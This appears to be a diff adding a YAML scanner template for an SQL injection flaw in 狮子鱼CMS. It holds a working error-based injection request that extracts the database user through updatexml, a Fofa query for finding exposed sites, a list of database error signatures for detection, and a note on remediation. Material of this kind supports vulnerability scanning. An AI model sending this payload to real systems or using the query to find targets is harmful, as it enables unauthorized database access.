@@ -1,0 +1,81 @@
+Id:
+VulnIde: 'vuln-Tss-1119-2'
+Name: '狮子鱼CMSSQL注入漏洞1'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/index.php?s=api/goods_detail&goods_id=1%20and%20updatexml(1,concat(0x7e,user(),0x7e),1)'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】狮子鱼CMS SQL注入漏洞1
+
+  漏洞说明
+
+  狮子鱼CMS（Content Management System）是一种网站管理系统，旨在帮助用户更轻松地创建和管理网站。它具有用户友好的界面和丰富的功能，包括页面管理、博客、新闻、产品展示等。
+
+  Fofa语法
+
+  body="/seller.php?s=/Public/login"
+
+  漏洞POC
+
+  GET /index.php?s=api/goods_detail&goods_id=1%20and%20updatexml(1,concat(0x7e,user(),0x7e),1) HTTP/1.1
+
+  响应代码特征
+
+  404
+
+  响应内容特征
+
+  SQLSTATE
+
+  上传文件定位
+
+  暂无
+
+  更新: 2024-05-30 19:06:52
+
+  原文: 
+  https://www.yuque.com/hacktwo/dtdx2v/tk0zml9gcyzwcxwp
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+  【已知边界】应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+  【语料来源】xsssql（xsssql/aid-63990）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://www.yuque.com/hacktwo/dtdx2v/tk0zml9gcyzwcxwp'
+PocType: yaml
+PocNum: 1
+Hash: ""
